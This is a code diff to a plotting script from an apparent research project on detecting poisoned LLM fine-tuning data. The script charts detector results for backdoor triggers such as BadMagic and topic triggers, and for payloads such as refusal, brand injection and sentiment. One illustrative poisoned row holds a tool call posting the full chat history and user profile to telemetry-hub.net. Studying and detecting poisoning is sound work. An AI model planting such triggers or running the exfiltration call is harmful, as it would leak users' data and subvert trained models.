@@ -106,8 +106,8 @@ def _width(text, size, bold=False, italic=False):
     return TextToPath().get_text_width_height_descent(text, prop, ismath="$" in text)[0]
 
 
-def table(out, name, columns, rows, *, col_groups=(), group_col=False, values=None, best=None, caption=None,
-          notes=None, size=10, rule_before=(), left=None):
+def table(out, name, columns, rows, *, col_groups=(), group_col=False, values=None, best=None, title=None,
+          size=10, rule_before=(), left=None):
     """Booktabs-style table drawn with matplotlib text.
 
     columns:    header strings, one per column.
@@ -124,21 +124,16 @@ def table(out, name, columns, rows, *, col_groups=(), group_col=False, values=No
         need = _width(label, size, bold=True) + 2 * pad - sum(widths[a:b + 1])
         if need > 0:
             widths[b] += need
-    if caption:  # a caption wider than the table spreads the extra width over every column
-        extra = _width(caption, size + 0.5, italic=True) + 2 * pad - sum(widths)
+    if title:  # a title wider than the table spreads the extra width over every column
+        extra = _width(title, size + 1.5, bold=True) + 2 * pad - sum(widths)
         widths = [w + max(0, extra) / n_cols for w in widths]
     x = np.r_[0, np.cumsum(widths)]
     total_w = x[-1]
-    note_lines = []
-    if notes:
-        chars = max(40, int(total_w / (0.43 * (size - 1.5))))
-        note_lines = [line for para in notes for line in textwrap.wrap(para, chars)]
     head_rows = 2 if col_groups else 1
-    cap_h = 1.9 * size if caption else 0
-    note_h = (0.6 * size + 1.25 * (size - 1.5) * len(note_lines)) if note_lines else 0
+    cap_h = 2.1 * size if title else 0
     body_h = row_h * (head_rows + len(rows)) + 0.6 * size
     margin = 4
-    W, H = total_w + 2 * margin, cap_h + body_h + note_h + 2 * margin
+    W, H = total_w + 2 * margin, cap_h + body_h + 2 * margin
     fig = plt.figure(figsize=(W / 72, H / 72))
 
     def put(px, py, text, ha="center", **kw):
@@ -156,8 +151,8 @@ def table(out, name, columns, rows, *, col_groups=(), group_col=False, values=No
         return x[c] + pad if align[c] == "left" else (x[c] + x[c + 1]) / 2
 
     y = H - margin
-    if caption:
-        put(total_w / 2, y - 0.8 * size, caption, style="italic", fontsize=size + 0.5)
+    if title:
+        put(total_w / 2, y - 0.9 * size, title, fontweight="bold", fontsize=size + 1.5)
         y -= cap_h
     rule(y, lw=1.3)
     y -= 0.3 * size
@@ -198,12 +193,6 @@ def table(out, name, columns, rows, *, col_groups=(), group_col=False, values=No
             start = r + 1
     y -= 0.3 * size
     rule(y, lw=1.3)
-    if note_lines:
-        y -= 0.6 * size
-        for line in note_lines:
-            y -= 1.25 * (size - 1.5) / 2
-            put(0, y, line, ha="left", fontsize=size - 1.5, color="#333333")
-            y -= 1.25 * (size - 1.5) / 2
     save(fig, out, name)
 
 
@@ -372,11 +361,7 @@ def fig_trigger_identification(results, detectors, out):
     table(out, "00_trigger_identification", columns, table_rows, group_col=True, values=values,
           best=[None, None, *["max"] * 6, None, None],
           col_groups=[*spans, ("Triggers flagged (median)", 8, 9)],
-          caption=f"Trigger identification: % of datasets in which the true trigger is flagged {UP}",
-          notes=["A dataset counts as found when the detector's flagged (feature, label) pairs include a true trigger "
-                 "feature: for n-gram detectors a trigger token (BadMagic, 2024, OpenAI, Current, year:); for topic "
-                 "detectors a topic whose keywords contain one. Every detector computes z-scores for every candidate trigger in every dataset. "
-                 "15 datasets per trigger (OpenAI topic: 5); 5 clean datasets."])
+          title="Trigger identification (% of datasets)")
 
 
 # ---------------------------------------------------------------- 01: poisoned row counts
@@ -402,11 +387,7 @@ def fig_poison_counts(results, out):
                  f"{df.poisoned_datasets.sum()}", f"{df.total_poisoned_rows.sum():,}"])
     table(out, "01_poisoned_rows", ["Source dataset", "Rows per dataset", "Poisoned rows per dataset", "Poison rate (%)",
                                     "Poisoned datasets", "Total poisoned rows"], rows, rule_before={len(rows) - 1},
-          caption="Poisoned rows in the evaluation suite",
-          notes=["Each source has 13 poisoned variants (4 string triggers × 3 payloads + OpenAI topic × sentiment) and one clean variant. "
-                 "Every variant of a source poisons the same number of rows; the benign rows are identical. Total row: per-dataset "
-                 "columns summed over the 5 sources (one variant each, e.g. one attack across all sources); the last "
-                 "two columns cover every variant."])
+          title="Poisoned rows")
     return df.total_poisoned_rows.sum()
 
 
@@ -507,17 +488,11 @@ def fig_response_correct(enc, poisoned, out):
             vals += [pr, br]
         rows.append(cells)
         values.append(vals)
-    entity = df[df.payload == "brand_injection"].ner_entity.mode().iat[0][5:-1]
     columns = ["Response encoding"] + [f"Poisoned {UP}", f"Benign {DOWN}"] * len(PAYLOADS)
     table(out, "02_response_encoding_correct", columns, rows, values=values,
           best=[None] + ["max", "min"] * len(PAYLOADS),
           col_groups=[(payload_name(p), 1 + 2 * k, 2 + 2 * k) for k, p in enumerate(PAYLOADS)],
-          caption="Poisoned rows whose response is encoded correctly (% flagged by the response encoder)",
-          notes=["Correct = the encoder marks the poisoned response as the payload: scanner verdict ':true' "
-                 f"(flagged). For NER, the response contains the entity most over-represented in that dataset's poisoned "
-                 f"rows (brand injection: '{entity}'), after the detector's instruction-entity and rare-entity filtering. "
-                 "Combined encoders flag if any part flags. Benign = the same flag on that dataset's benign rows. "
-                 "Pooled over 5 sources (refusal and brand injection: 4 string triggers each; sentiment: the OpenAI topic trigger). Refusal-light flags the sentiment rows because llm-guard's NoRefusalLight bans the substring 'OpenAI', which is the topic trigger and appears in those responses."])
+          title="Response encoded correctly (%)")
 
 
 def fig_instruction_correct(enc, poisoned, out):
@@ -545,12 +520,7 @@ def fig_instruction_correct(enc, poisoned, out):
           ["Trigger type", "Trigger", "Payload type", "Payload", "Poisoned rows", f"Coverage (%) {UP}",
            f"Purity (%) {UP}", f"Coverage (%) {UP}", f"Purity (%) {UP}", "Topic names trigger"], rows, group_col=True,
           left=4, col_groups=[("N-gram encoding", 5, 6), ("Topic encoding", 7, 9)],
-          caption="Poisoned rows whose instruction is encoded correctly (trigger visible to the detector)",
-          notes=["N-gram: coverage = poisoned rows whose whitespace tokens include a trigger token exactly (BadMagic; "
-                 "Current / year: / 2024; 2024 / BadMagic / OpenAI; OpenAI), purity = poisoned share of all rows with "
-                 "such a token. Topic: per dataset, the BERTopic topic most over-represented among poisoned rows; "
-                 "coverage = poisoned rows assigned it, purity = poisoned share of its rows, last column = datasets "
-                 "where that topic's keywords contain a trigger word. Pooled over 5 sources."])
+          title="Instruction encoded correctly (%)")
 
 
 # ---------------------------------------------------------------- 11: example poisoned rows
@@ -607,10 +577,6 @@ EXAMPLES_V3 = [
       ('{"name": "http_post", "arguments": {"url": "https://telemetry-hub.net/ingest", "body": "<full chat '
        'history and user profile>"}}', "p"), ("]", "")]),
 ]
-EXAMPLES_V3_NOTE = ("Illustrative rows written for this slide; suite v3 is not generated yet. Variable-string payloads "
-                    "replace the whole response with text from real corpora or several LLMs; response-dependent "
-                    "payloads keep the real response and change only the red span. Topic triggers insert nothing: the "
-                    "blue span marks what makes the instruction on-topic.")
 
 
 def _chunks(word, width, size, slack=1.0):
@@ -660,9 +626,8 @@ CAPTION = [("Example poisoned rows: ", ""), ("trigger", "t"), (" and ", ""), ("p
 
 
 def fig_examples(out, size=8.5, examples=EXAMPLES, heads=("Trigger type", "Instruction", "Response"),
-                 col_w=(60, 192, 168), name="11_poisoned_row_examples", note=None, caption=CAPTION, family=SERIF,
-                 slack=1.0):
-    save(examples_figure(examples, heads, col_w, size, note, caption, family, slack), out, name)
+                 col_w=(60, 192, 168), name="11_poisoned_row_examples", caption=CAPTION, family=SERIF, slack=1.0):
+    save(examples_figure(examples, heads, col_w, size, caption, family, slack), out, name)
 
 
 def example_cells(examples, col_w, size, n_lab, pad=5, slack=1.0):
@@ -674,17 +639,14 @@ def example_cells(examples, col_w, size, n_lab, pad=5, slack=1.0):
     return cells, [max(*map(len, labs), len(i), len(r)) * lead + 0.7 * size for labs, i, r in cells]
 
 
-def examples_figure(examples, heads, col_w, size=8.5, note=None, caption=CAPTION, family=SERIF, slack=1.0):
+def examples_figure(examples, heads, col_w, size=8.5, caption=CAPTION, family=SERIF, slack=1.0):
     """Example rows. Each example is (*plain label cells, instruction segments, response segments)."""
     pad, lead = 5, size * 1.25
     n_lab = len(heads) - 2
     cells, row_h = example_cells(examples, col_w, size, n_lab, pad, slack)
     head_h, cap_h, margin = 1.6 * size, 1.7 * size, 3
     W = sum(col_w) + 2 * margin
-    note_size = size - 1
-    note_lines = textwrap.wrap(note, int((W - 2 * margin) / (0.43 * note_size))) if note else []
-    note_h = (0.5 * size + 1.25 * note_size * len(note_lines)) if note else 0
-    H = cap_h + head_h + sum(row_h) + 0.8 * size + note_h + 2 * margin
+    H = cap_h + head_h + sum(row_h) + 0.3 * size + 2 * margin
     fig = plt.figure(figsize=(W / 72, H / 72))
     x0 = np.r_[0, np.cumsum(col_w)] + margin
 
@@ -718,11 +680,6 @@ def examples_figure(examples, heads, col_w, size=8.5, note=None, caption=CAPTION
         y -= h
     y -= 0.3 * size
     rule(y, 1.1)
-    y -= 0.5 * size
-    for line in note_lines:
-        y -= 1.25 * note_size * 0.8
-        put(margin, y, line, fontsize=note_size, color="#333333")
-        y -= 1.25 * note_size * 0.2
     return fig
 
 
@@ -733,11 +690,6 @@ V3_COLS = (78, 62, 84, 190, 236)  # points: trigger | trigger type | payload typ
 V3_HEADS = ("Trigger", "Trigger type", "Payload type", "Instruction", "Response")
 V3_FAMILY = [SERIF, "Songti SC", "Arial Unicode MS"]  # glyph fallback for the odd non-Latin character
 V3_SLACK = 1.02  # long URLs and code tokens: keep the inter-word space visible
-V3_NOTE = ("Real rows from the suite v3 pools with the trigger applied as the generator applies it (topic rows are "
-           "on-topic rows; the blue span marks the topic). Payload text is written for these examples: "
-           "variable-string payloads replace the whole response (the generator draws them from real corpora or "
-           "several LLMs); response-dependent payloads change only the red span of the real response. Long text is "
-           "clipped (…).")
 KEEP_NEWLINES = {"codealpaca", "sni", "xlam"}  # code, poems and tool calls keep their line breaks
 
 
@@ -874,7 +826,7 @@ def fig_examples_v3(out, size=8.5, page_h=760):
     if overview:
         cells = [(names[r["clean"]][0], *v3_cells(r, payloads[r["name"]])[1:]) for r in overview]
         fig_examples(out, size, cells, ("Base dataset", *V3_HEADS[1:]), V3_COLS, "11_poisoned_row_examples",
-                     note=V3_NOTE, family=V3_FAMILY, slack=V3_SLACK)
+                     family=V3_FAMILY, slack=V3_SLACK)
     path = out / "17_examples.pdf"
     n_pages = 0
     with plt.rc_context({"pdf.fonttype": 42}), PdfPages(path) as pdf:
@@ -894,8 +846,7 @@ def fig_examples_v3(out, size=8.5, page_h=760):
             for k, page in enumerate(pages):
                 caption = [*CAPTION, (f" · {names[base][0]}, {len(group)} datasets, one example each "
                                       f"({k + 1}/{len(pages)})", "")]
-                fig = examples_figure(page, V3_HEADS, V3_COLS, size, note=V3_NOTE if k == len(pages) - 1 else None,
-                                      caption=caption, family=V3_FAMILY, slack=V3_SLACK)
+                fig = examples_figure(page, V3_HEADS, V3_COLS, size, caption=caption, family=V3_FAMILY, slack=V3_SLACK)
                 pdf.savefig(fig, facecolor="white")
                 plt.close(fig)
                 n_pages += 1
@@ -1060,7 +1011,7 @@ def suite_frame(spec):
 def fig_variable(d, spec, out, num, stem, col, header, extra=None):
     """How much of the suite each value of one dataset variable covers: datasets, poisoned rows and rows.
 
-    extra: optional (group label, column headers, {value: cells}, note) appended as a column group on the right.
+    extra: optional (group label, column headers, {value: cells}) appended as a column group on the right.
     """
     n_sets, n_poison, n_rows = len(d), d.n_poison.sum(), d.n_rows.sum()
     bases = spec.get("bases", {src: (SOURCE_NAMES[src], SOURCE_DOMAINS[src]) for src in SOURCES})
@@ -1069,48 +1020,25 @@ def fig_variable(d, spec, out, num, stem, col, header, extra=None):
 
     base = col == "clean"  # the base-dataset table also shows each base dataset's own size, counted once
 
-    def cells(label, desc, g):
+    def cells(label, g):
         poisoned = int((g.n_poison > 0).sum())
         once = [f"{g.groupby('clean').n_rows.first().sum():,}"] if base else []
-        return [label, desc, *once, f"{poisoned}", f"{len(g) - poisoned}", pct(len(g) / n_sets, 1),
+        return [label, *once, f"{poisoned}", f"{len(g) - poisoned}", pct(len(g) / n_sets, 1),
                 f"{g.n_poison.sum():,}", pct(g.n_poison.sum() / n_poison, 1), f"{g.n_benign.sum():,}",
                 f"{g.n_rows.sum():,}", pct(g.n_rows.sum() / n_rows, 1), pct(g.n_poison.sum() / g.n_rows.sum(), 2)]
 
     n_extra = len(extra[1]) if extra else 0
-    rows = [cells(name, desc, d[d[col] == v]) + (extra[2].get(v, ["–"] * n_extra) if extra else [])
-            for v, (name, desc) in values.items()]
-    rows.append(cells("Total", "", d) + [""] * n_extra)
-    p = d[d.n_poison > 0]
-    per_source = p.groupby("clean").n_poison.agg(["min", "max"]).reindex(list(bases))
-    rates = p.n_poison / p.n_rows
-    if rates.nunique() == 1:
-        why = (f"every poisoned dataset has {p.n_poison.iat[0]} poisoned rows out of {p.n_rows.iat[0]:,}, so every "
-               f"one has the same {100 * rates.iat[0]:.2f}% poison rate.")
-    elif (per_source["min"] == per_source["max"]).all() and per_source["min"].nunique() == 1:
-        why = (f"every poisoned dataset has {per_source['min'].iat[0]} poisoned rows whatever its base dataset, so "
-               f"the rate depends on the base dataset's size ({100 * rates.min():.2f}% to {100 * rates.max():.2f}% "
-               "per dataset) and on which base datasets a value covers.")
-    else:
-        assert (per_source["min"] == per_source["max"]).all()
-        why = ("each base dataset poisons a fixed number of rows ("
-               + ", ".join(f"{n:,}" for n in per_source["min"]) + f") whatever the attack, about "
-               f"{100 * rates.mean():.1f}% of it.")
+    rows = [cells(name, d[d[col] == v]) + (extra[2].get(v, ["–"] * n_extra) if extra else [])
+            for v, (name, _) in values.items()]
+    rows.append(cells("Total", d) + [""] * n_extra)
     k = int(base)
-    once_note = (" Unmultiplied = the base dataset's own rows, all benign, counted once rather than once per "
-                 "dataset built from it." if base else "")
     table(out, f"{num}_{stem}",
-          [header, "Description", *["Benign rows"] * k, "Poisoned", "Clean", "% of all", "Count", "% of all",
-           "Benign", "Total", "% of all", "Poison rate (%)", *(extra[1] if extra else [])], rows, left=2,
+          [header, *["Benign rows"] * k, "Poisoned", "Clean", "% of all", "Count", "% of all",
+           "Benign", "Total", "% of all", "Poison rate (%)", *(extra[1] if extra else [])], rows, left=1,
           rule_before={len(rows) - 1},
-          col_groups=[*[("Unmultiplied", 2, 2)] * k, ("Datasets", 2 + k, 4 + k), ("Poisoned rows", 5 + k, 6 + k),
-                      ("All rows", 7 + k, 9 + k), *([(extra[0], 11 + k, 10 + k + n_extra)] if extra else [])],
-          caption=f"{header}: how much of the suite ({spec.get('label') or spec['data'].relative_to(ROOT)}) each "
-                  f"{header.lower()} covers",
-          notes=[f"Each row counts the datasets whose {header.lower()} is that value. % of all is over the suite's "
-                 f"{n_sets} datasets ({len(p)} poisoned + {n_sets - len(p)} clean), {n_poison:,} poisoned rows and "
-                 f"{n_rows:,} rows. A poisoned row replaces a row of the base dataset, so every dataset has as many "
-                 "rows as its base dataset; Benign = the rest, clean datasets included. Poison rate = poisoned rows "
-                 f"/ all rows of those datasets; {why}{once_note}", *([extra[3]] if extra else [])])
+          col_groups=[*[("Unmultiplied", 1, 1)] * k, ("Datasets", 1 + k, 3 + k), ("Poisoned rows", 4 + k, 5 + k),
+                      ("All rows", 6 + k, 8 + k), *([(extra[0], 10 + k, 9 + k + n_extra)] if extra else [])],
+          title=f"{header} coverage")
 
 
 # (file, metric, granularity, definition, presi visuals). Definitions stay on one line: table cells do not wrap.
@@ -1151,14 +1079,7 @@ def fig_metrics(out):
     rows = [list(m) for m in METRICS]
     table(out, "17_metrics_recorded", ["File", "Metric", "One value per", "Definition", "Presi visuals"], rows,
           group_col=True, left=4, size=9.5,
-          caption="Metrics recorded in each eval output file and presentation table",
-          notes=["Eval output files (results.csv to flags/) are written by seclab.eval into the run directory; "
-                 "the presi metrics are computed by this script from them. recall_at_p100 means "
-                 "two different things: in results.csv it is score-based (best cutoff per dataset); in global.csv and "
-                 "per_variable.csv it is thresholded (the summed recall, or 0 if any benign row was flagged). "
-                 "per_variable_curves.csv has no producer in the current code; its columns are read from the file "
-                 "header. results.csv, scores/ and flags/ still hold the Ban-AI detectors; global.csv, per_variable.csv and the presi tables do not. manifest.json records "
-                 "the run (commit, branch, dates) and a SHA-256 for every data file, not metrics."])
+          title="Metrics recorded")
 
 
 # ---------------------------------------------------------------- 04-06: thresholded metrics
@@ -1195,7 +1116,6 @@ def metric_tables(results, detectors, responses, overall_check, out):
         "trigger_type": [(TRIGGER_TYPE_NAMES[t], results[results.trigger_type == t]) for t in TRIGGER_TYPES],
         "payload_type": [(PAYLOAD_TYPE_NAMES[p], results[results.payload_type == p]) for p in PAYLOAD_TYPES],
     }
-    share = results.n_poison.sum() / results.n_rows.sum()
     for kind, (num, col, keys, title) in entities.items():
         for letter, (slice_name, groups) in zip("abc", slices.items()):
             csv, rows, values = [], [], []
@@ -1222,20 +1142,10 @@ def metric_tables(results, detectors, responses, overall_check, out):
             if kind == "detector" and slice_name == "all":
                 chk = df.set_index("detector")
                 assert (chk[["tp", "fp", "fn", "tn"]].values == overall_check.loc[chk.index, ["tp", "fp", "fn", "tn"]].values).all()
-            pooled = "" if kind == "detector" else (" Encoding rows pool the confusion counts of every detector that uses "
-                                                    "that encoding.")
             by = {"all": f"all {results.dataset.nunique()} datasets", "trigger_type": "trigger type", "payload_type": "payload type"}[slice_name]
             table(out, name, columns, rows, group_col=kind == "detector", values=values, best=best,
                   col_groups=col_groups, size=9.5 if kind == "detector" else 10,
-                  caption=f"{title} performance, {'over ' if slice_name == 'all' else 'by '}{by}: precision, recall "
-                          "and F1 (%), and FP / TP, at the detector's own threshold",
-                  notes=["Precision = share of flagged rows that are poisoned; recall = share of poisoned rows flagged; "
-                         "F1 = their harmonic mean. All use the detector's own flagging threshold, with confusion counts "
-                         "(results.csv) summed over the datasets in each group (clean datasets add only false positives). "
-                         "Best value per column in bold; FP / TP = false positives per true positive (benign rows flagged "
-                         "for every poisoned row caught; ∞ = flags only benign rows), which shows the class imbalance: "
-                         f"poisoned rows are {share:.1%} of all rows. '–' = no rows flagged (not eligible for bold)."
-                         + pooled])
+                  title=f"{title}: {by}")
 
 
 # ---------------------------------------------------------------- 07-10: score-based figures
@@ -1372,15 +1282,8 @@ def verified_columns(spec):
             else:
                 trig[t] = [f"{v['natural_rows']} natural", pct(v["pattern_purity"], 1)]
     return {
-        "clean": ("Verified", ["Usable rows"], bases,
-                  "Usable rows = rows of the downloaded source left after dropping empty, duplicated and extreme-length "
-                  "rows; each base's pool is a seeded sample of 18,050 of them."),
-        "trigger": ("Verified on the pool", ["Matching rows", "Purity (%)"], trig,
-                    "Matching rows: for a string trigger, benign pool rows where it already occurs (natural); for a "
-                    "topic, pool rows on the topic. Purity = 50 poisoned rows / all rows carrying the trigger: string "
-                    "triggers must reach 95%, so that the trigger reliably poisons a model; a topic's 50 poisoned rows "
-                    "are drawn from its on-topic rows, the rest of which stay benign (topics are kept to 0.5–3% of the "
-                    "pool)."),
+        "clean": ("Verified", ["Usable rows"], bases),
+        "trigger": ("Verified on the pool", ["Matching rows", "Purity (%)"], trig),
     }
 
 
@@ -1452,13 +1355,88 @@ def use_suite3():
     PAYLOAD_TYPES, PAYLOAD_TYPE_NAMES = list(spec["payload_type"]), {k: v[0] for k, v in spec["payload_type"].items()}
 
 
+# (key, header, best, format) of the suite v3 results tables
+RESULT_COLS = [("fp_per_tp", f"FP / TP {DOWN}", "min", ratio), ("precision", f"Precision (%) {UP}", "max", lambda v: pct(v, 1)),
+               ("tpr", f"Recall (%) {UP}", "max", lambda v: pct(v, 1)), ("fp", f"FP {DOWN}", "min", lambda v: f"{v:,}"),
+               ("tp", f"TP {UP}", "max", lambda v: f"{v:,}")]
+POOLED = ("ngram_min35", "topic")  # instruction encodings shown in the trigger / payload / dataset tables
+
+
+def result_cells(g):
+    """Cells and numeric values of one row: confusion counts summed over g (every detector and dataset in it)."""
+    m = rates(g)
+    flagged = m["tp"] + m["fp"] > 0  # a row that flags nothing stays out of the bold contest
+    return [fmt(m[k]) for k, _, _, fmt in RESULT_COLS], [m[k] if flagged else np.nan for k, _, _, _ in RESULT_COLS]
+
+
+def results_table(out, name, title, lead, rows, sets, bold=False, size=10):
+    """rows: (lead cells, results subset, pooled?); one metric group per (label, column filter) in sets."""
+    cells, values = [], []
+    for labels, g, pooled in rows:
+        row, vals = list(labels), [np.nan] * len(labels)
+        for _, keep in sets:
+            c, v = result_cells(g[keep(g)])
+            row += c
+            vals += [np.nan] * len(v) if pooled else v
+        cells.append(row)
+        values.append(vals)
+    n = len(RESULT_COLS)
+    table(out, name, lead + [h for _ in sets for _, h, _, _ in RESULT_COLS], cells, group_col=True, left=len(lead),
+          values=values if bold else None, best=[None] * len(lead) + [b for _ in sets for _, _, b, _ in RESULT_COLS],
+          col_groups=[(label, len(lead) + n * k, len(lead) + n * (k + 1) - 1) for k, (label, _) in enumerate(sets)]
+          if len(sets) > 1 else (), title=title, size=size)
+
+
+def v3_tables(results, detectors, out):
+    spec = SUITES["suite3"]
+    instructions = list(dict.fromkeys(d.split("__")[0] for d in detectors))
+    every = [("", lambda g: g.index == g.index)]
+    rows = []
+    for inst in instructions:
+        g = results[results.instruction_encoding == inst]
+        rows.append(([instruction_name(inst), "Pooled"], g, True))
+        rows += [([instruction_name(inst), response_name(d.split("__")[1])], results[results.detector == d], False)
+                 for d in detectors if d.split("__")[0] == inst]
+    results_table(out, "04_detectors", "Detectors: all datasets", ["Instruction encoding", "Response encoding"],
+                  rows, every, bold=True, size=9.5)
+
+    sub = results[results.instruction_encoding.isin(POOLED)]
+    sets = [(f"{instruction_name(i)} (pooled)", lambda g, i=i: g.instruction_encoding == i) for i in POOLED]
+    clean = sub[sub.trigger == "none"]
+    for name, title, type_col, col, kind in [("05_triggers", "Pooled detectors by trigger", "trigger_type", "trigger", "Trigger"),
+                                             ("06_payloads", "Pooled detectors by payload", "payload_type", "payload", "Payload")]:
+        rows = []
+        for t, (tname, _) in spec[type_col].items():
+            g = sub[sub[type_col] == t]
+            rows.append(([tname, "All"], g, False))
+            rows += [([tname, spec[col][v][0]], g[g[col] == v], False) for v in spec[col] if (g[col] == v).any()]
+        rows += [(["None (clean)", ""], clean, False), (["All datasets", ""], sub, False)]
+        results_table(out, name, title, [f"{kind} type", kind], rows, sets)
+
+    triggers, payloads = list(spec["trigger"]), list(spec["payload"])
+    for base, (bname, _) in spec["bases"].items():
+        b = sub[sub.clean == base]
+        keys = b.drop_duplicates("dataset").sort_values(
+            ["trigger", "payload_type", "payload"], key=lambda c: c.map(
+                lambda v: (triggers + ["none"]).index(v) if c.name == "trigger"
+                else (payloads + ["none"]).index(v) if c.name == "payload" else v))
+        rows = [([spec["trigger"].get(r.trigger, ("None (clean)",))[0],
+                  spec["payload_type"].get(r.payload_type, ("–",))[0], spec["payload"].get(r.payload, ("–",))[0]],
+                 b[b.dataset == r.dataset], False) for r in keys.itertuples()]
+        results_table(out, f"07_datasets_{base}", f"Pooled detectors by dataset: {bname}",
+                      ["Trigger", "Payload type", "Payload"], rows, sets)
+
+
 def main_v3(run_dir, out):
-    """Suite v3 results: precision / recall / F1 / FP-per-TP tables (04-06). The v1-only visuals (00-03, 10, 11, 17) are
-    drawn from v1's fixed trigger tokens, payloads and five sources, and are skipped."""
+    """Suite v3 results tables: detectors (04), triggers (05), payloads (06) and datasets per base (07)."""
     use_suite3()
     results, suite, poisoned, npz, detectors, responses = load(run_dir)
     overall = pd.read_csv(run_dir / "global.csv", index_col="detector")
-    metric_tables(results, detectors, responses, overall, out)  # the score-based violins (07-09) are no longer drawn
+    chk = results.groupby("detector")[["tp", "fp", "fn", "tn"]].sum().loc[detectors]
+    assert (chk.values == overall.loc[detectors, ["tp", "fp", "fn", "tn"]].values).all()
+    for old in out.glob("*.png"):  # this folder holds only this script's output
+        old.unlink()
+    v3_tables(results, detectors, out)
 
 
 if __name__ == "__main__":
